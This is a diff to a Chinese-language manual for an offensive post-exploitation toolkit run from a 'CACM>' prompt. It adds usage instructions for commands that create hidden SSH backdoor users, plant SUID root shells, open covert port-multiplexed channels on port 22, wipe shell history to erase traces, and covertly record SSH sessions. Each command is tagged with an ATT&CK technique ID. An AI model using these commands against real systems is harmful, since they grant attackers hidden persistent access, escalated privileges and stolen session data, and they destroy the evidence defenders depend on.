@@ -1510,6 +1510,130 @@ CACM> tit read 9999
 [2024-01-15 14:30:30] mysql -u root -p
 ```
 
+#### ssh_backdoor - SSH后门用户管理
+**功能**: 创建和管理SSH后门用户，实现权限维持
+
+**ATT&CK**: T1136.001 (创建账户：本地账户)
+
+**用法**:
+```bash
+# 创建SSH后门用户
+ssh_backdoor add backup_user
+
+# 列出所有后门用户
+ssh_backdoor list
+
+# 删除后门用户
+ssh_backdoor remove backup_user
+
+# 隐藏用户（从who、w等命令中隐藏）
+ssh_backdoor hide backup_user
+
+# 测试SSH连接
+ssh_backdoor test backup_user
+
+# 配置SSH服务
+ssh_backdoor config
+```
+
+#### suidshell - SUID Shell后门
+**功能**: 创建SUID权限的shell后门，用于权限提升
+
+**ATT&CK**: T1548.001 (滥用提升控制机制：Setuid和Setgid)
+
+**用法**:
+```bash
+# 创建SUID shell后门
+suidshell create /tmp/.shell
+
+# 删除SUID shell后门
+suidshell delete /tmp/.shell
+
+# 列出现有的SUID shell
+suidshell list
+```
+
+#### portmux - 端口复用
+**功能**: 实现端口复用，在现有服务端口上建立隐蔽通道
+
+**ATT&CK**: T1090.001 (内部代理)
+
+**用法**:
+```bash
+# 设置端口复用（将22端口复用为4444）
+portmux setup 22 4444 secret_trigger
+
+# 激活端口复用
+portmux activate target.com:22 secret_trigger
+
+# 停用端口复用
+portmux deactivate target.com:22 secret_trigger
+
+# 测试端口复用
+portmux test target.com 22 secret_trigger
+```
+
+#### historydel - 历史命令清理
+**功能**: 删除shell历史命令记录，清除操作痕迹
+
+**ATT&CK**: T1070.003 (指标移除：清除命令历史)
+
+**用法**:
+```bash
+# 删除指定行范围的历史命令
+historydel 100-200
+
+# 删除包含特定关键词的历史命令
+historydel keyword "password"
+
+# 清空整个历史文件
+historydel clear
+
+# 删除最近N条命令
+historydel last 50
+```
+
+#### sshmon - SSH监控和数据传输
+**功能**: 监控SSH连接和数据传输，记录SSH会话内容
+
+**ATT&CK**: T1040 (网络嗅探)
+
+**用法**:
+```bash
+# 启动SSH监控
+sshmon start
+
+# 启动监控并指定输出文件
+sshmon start --output /tmp/.ssh_logs
+
+# 启动加密监控
+sshmon start --encrypt secret_key
+
+# 启动隐蔽模式监控
+sshmon start --stealth --silent
+
+# 查看监控状态
+sshmon status
+
+# 查看监控日志
+sshmon logs
+
+# 查看最近日志
+sshmon logs --tail
+
+# 查看原始日志
+sshmon logs --raw
+
+# 解密查看日志
+sshmon logs --decrypt secret_key
+
+# 停止监控
+sshmon stop
+
+# 清理所有监控数据
+sshmon clean
+```
+
 ### 案例3: 数据收集与隐蔽传输
 
 ```bash
@@ -1664,7 +1788,7 @@ CACM> hide status
 ### 文件操作类
 | 命令 | 功能 | ATT&CK | 示例 |
 |------|------|--------|------|
-| `wfind` | 可写目录查找 | T1083 | `wfind --world-writable` |
+| `wfind` | 可写目录查找 | T1083 | `wfind /tmp /var` |
 | `hgrep` | 高级文本搜索 | T1083 | `hgrep password /etc/` |
 | `find_subdomains` | 文件中搜索子域名 | T1083 | `find_subdomains company.com` |
 | `enc` | 文件加密 | T1027 | `enc secret.txt` |
@@ -1698,6 +1822,10 @@ CACM> hide status
 | `xtmux` | 隐藏tmux会话 | T1564.001 | `xtmux new -s hidden` |
 | `bin` | 工具下载 | T1105 | `bin nmap curl jq` |
 | `lpe` | 权限提升检测 | T1068 | `lpe --fast` |
+| `ssh_backdoor` | SSH后门用户 | T1136.001 | `ssh_backdoor create backup_user` |
+| `suidshell` | SUID shell后门 | T1548.001 | `suidshell create /tmp/.shell` |
+| `portmux` | 端口复用 | T1090.001 | `portmux setup 22 4444` |
+| `sshmon` | SSH监控 | T1040 | `sshmon start` |
 
 ### 时间戳操作类
 | 命令 | 功能 | ATT&CK | 示例 |
@@ -1710,6 +1838,7 @@ CACM> hide status
 | 命令 | 功能 | ATT&CK | 示例 |
 |------|------|--------|------|
 | `xlog` | 日志清理 | T1070.003 | `xlog /var/log/auth.log "pattern"` |
+| `historydel` | 历史命令清理 | T1070.003 | `historydel 100-200` |
 
 ### 实用工具类
 | 命令 | 功能 | ATT&CK | 示例 |
